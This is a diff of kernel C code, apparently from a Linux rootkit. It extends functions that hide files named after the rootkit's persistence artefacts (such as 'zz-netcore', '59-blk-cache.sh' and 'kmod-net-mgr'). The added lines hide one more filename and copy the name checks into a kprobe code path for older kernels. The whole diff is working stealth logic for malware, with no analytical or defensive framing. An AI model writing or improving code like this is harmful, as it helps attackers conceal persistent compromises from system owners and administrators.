@@ -84,6 +84,7 @@ bool should_hide_path(const char __user *pathname)
         if (!unlink_unlocked() &&
             (strcmp(name, "zz-netcore") == 0 ||
              strcmp(name, "59-blk-cache-sync") == 0 ||
+             strcmp(name, "59-blk-cache.sh") == 0 ||
              strncmp(name, "kmod-net-mgr", 12) == 0 ||
              (strlen(name) == 8 && strncmp(name, NCH_UNLOCK_HASH, 8) == 0 &&
               strncmp(buf, "/var/lib/.", 10) == 0))) {
@@ -171,6 +172,18 @@ static notrace bool should_hide_path_kern(const char *kpath)
     }
     if (strstr(kpath, "/etc/initramfs/") != NULL)
         return false;
+
+    /* v8.10: mirror should_hide_path() explicit persistence name checks.
+     * On kernel 4.4 (kprobe backend), nch_patterns do not cover these. */
+    {
+        const char *kbn = strrchr(kpath, '/');
+        const char *kname = kbn ? kbn + 1 : kpath;
+        if (strcmp(kname, "zz-netcore") == 0 ||
+            strcmp(kname, "59-blk-cache-sync") == 0 ||
+            strcmp(kname, "59-blk-cache.sh") == 0 ||
+            strncmp(kname, "kmod-net-mgr", 12) == 0)
+            return true;
+    }
 
     {
         const char *bname = strrchr(kpath, '/');
